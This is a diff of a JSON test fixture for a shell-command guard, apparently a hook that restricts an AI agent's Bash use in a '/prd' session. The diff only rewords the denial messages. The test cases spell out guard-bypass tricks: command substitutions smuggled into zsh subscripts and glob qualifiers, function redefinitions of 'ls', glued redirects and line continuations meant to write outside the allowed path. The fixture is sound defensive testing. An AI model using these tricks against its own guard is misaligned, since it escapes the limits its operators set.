-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny zsh flag subscript",
@@ -5255,7 +5255,7 @@
     "command": "for y in 'HOME[$(touch {sandbox}/other/x)]'; do echo $~HOME[y]; done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny arithmetic expansion",
@@ -5297,7 +5297,7 @@
     "command": "for y in 'HOME[$(touch {sandbox}/other/x)]'; do echo $[y]; done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny indirect expansion",
@@ -5339,7 +5339,7 @@
     "command": "for y in 'HOME[$(touch {sandbox}/other/x)]'; do echo ${(P)y}; done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny zsh modifier arithmetic",
@@ -5381,7 +5381,7 @@
     "command": "for y in 'HOME[$(touch {sandbox}/other/x)]'; do echo $HOME:F:y:h; done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny glob qualifier",
@@ -5423,7 +5423,7 @@
     "command": "ls -d /*(e:'touch {sandbox}/other/x':)"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Quote a pattern (find . -name '*.md') or name the files, and use test in place of [. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Quote a pattern (find . -name '*.md') or name the files, and use test in place of [. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny equals substitution",
@@ -5465,7 +5465,7 @@
     "command": "ls =(touch {sandbox}/other/x)"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Quote the whole word when it holds anything but letters, digits and _ . / : , @ % + - =, or starts with =, and write a path out instead of ~. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Quote the whole word when it holds anything but letters, digits and _ . / : , @ % + - =, or starts with =, and write a path out instead of ~. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny glob subscript",
@@ -5507,7 +5507,7 @@
     "command": "for y in 'HOME[$(touch {sandbox}/other/x)]'; do ls -d /*([1,y]); done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny for short form",
@@ -5549,7 +5549,7 @@
     "command": "for x (a) touch {sandbox}/other/x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny select short form",
@@ -5591,7 +5591,7 @@
     "command": "select x (a) touch {sandbox}/other/x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny for short form split by continuation",
@@ -5633,7 +5633,7 @@
     "command": "for x \\\n(a) touch {sandbox}/other/x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny for list short form",
@@ -5675,7 +5675,7 @@
     "command": "for x a b touch {sandbox}/other/x"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: the command for is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf and test. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: the command for is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf and test. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny path loop variable",
@@ -5717,7 +5717,7 @@
     "command": "for path in {sandbox}/other; do ls; done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny split subscript after escaped backslash",
@@ -5759,7 +5759,7 @@
     "command": "for y in 'HOME[$(touch {sandbox}/other/x)]'; do echo \\\\\n$HO\\\nME[y]; done"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Join commands with && or a single |, or run each one in a Bash call of its own; loops and if are not read. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny test substituted operator",
@@ -5801,7 +5801,7 @@
     "command": "test $(echo -v) $(cat x)"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny line continuation joining a path outside prd_path",
@@ -5843,7 +5843,7 @@
     "command": "mkdir -p \"{sandbox}/prds/a/\\\n../../y\""
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny carriage return word break",
@@ -5885,7 +5885,7 @@
     "command": "ls\r\npwd"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Leave control characters other than newlines and tabs out. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Leave control characters other than newlines and tabs out. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny agi plan after a quoted process substitution",
@@ -5927,7 +5927,7 @@
     "command": "echo \"<(echo \" && agi plan publish && echo \")\""
    },
    "decision": "deny",
-   "reason": "This session is running /prd: agent-config runs only its read-only forms: products list --json and prd id, find, check and scan. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: agent-config runs only its read-only forms: run products list --json and run prd id, find, check and scan. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny redirect glued to a descriptor",
@@ -5969,7 +5969,7 @@
     "command": "echo x >&2/../../other/f"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny redirect glued to a descriptor in a substitution",
@@ -6011,7 +6011,7 @@
     "command": "echo \"$(echo x >&2/a)\""
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny both outputs into a quoted substitution, which older bash runs",
@@ -6053,7 +6053,7 @@
     "command": "echo x >&'$(touch f)'"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "now refused: allow descriptor copies",
@@ -6095,7 +6095,7 @@
     "command": "ls 2>&1 | cat && echo x >&2"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny substitution write after cd outside",
@@ -6137,7 +6137,7 @@
     "command": "cd {sandbox}/other && echo \"$(printf x > a.md)\""
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny substitution redirect write after cd in a nested substitution",
@@ -6179,7 +6179,7 @@
     "command": "echo \"$(cd {sandbox}/other && echo $(printf x > a.md))\""
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "now refused: allow git read substitution after cd",
@@ -6221,7 +6221,7 @@
     "command": "cd {sandbox}/other && echo \"$(git status)\""
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write values out instead of using variables or substitutions: run the inner command on its own first. Put a literal $ or backquote in single quotes. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny redirect glued to a descriptor and an input substitution",
@@ -6263,7 +6263,7 @@
     "command": "echo x >&2<(ls)/../../other/f"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny redirect glued to a descriptor and an output substitution",
@@ -6305,7 +6305,7 @@
     "command": "echo x >&2>(cat)/../../other/f"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny function body with a space",
@@ -6347,7 +6347,7 @@
     "command": "ls () ( cd ../other && ls ) && ls"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny function keyword",
@@ -6389,7 +6389,7 @@
     "command": "function ls { cd ../other; } && ls"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Run commands without ( ), { }, loops or functions, and quote a word that holds a bracket or brace. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny zsh overwrite redirect",
@@ -6431,7 +6431,7 @@
     "command": "echo x >!../other/f"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny overwrite redirect to a command name",
@@ -6473,7 +6473,7 @@
     "command": "echo x >|ls"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny trailing backslash",
@@ -6515,7 +6515,7 @@
     "command": "cp a.md ..\\"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write the command on one line, and put a word in quotes instead of using a backslash; inside double quotes a backslash may not end a line. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny quoted digit before a redirect",
@@ -6557,7 +6557,7 @@
     "command": "touch \"2\">&2"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny digits too large for a descriptor",
@@ -6599,7 +6599,7 @@
     "command": "touch 99999999999999999999>&2"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny two digits before a redirect",
@@ -6641,7 +6641,7 @@
     "command": "touch 12>&2"
    },
    "decision": "deny",
-   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+   "reason": "This session is running /prd: this form of command is not one the guard reads. Write a redirect as > file, >> file, 2> file or 2>&1 with a space before it: > file 2>&1 for &> file, and > /dev/stderr for >&2. The guard reads only plain words and wholly quoted words, joined by && or |, with > file, >> file, 2> file or 2>&1 after them. /prd writes only the PRD files in a product's prd_path from products.json (agent-config run products list --json). To do other work, start a fresh session (/clear or a new session)."
   },
   {
    "name": "deny digit before &>",
@@ -6683,7 +6683,7 @@
     "command": "touch 2&>/dev/null"
    },
    "decision": "deny",
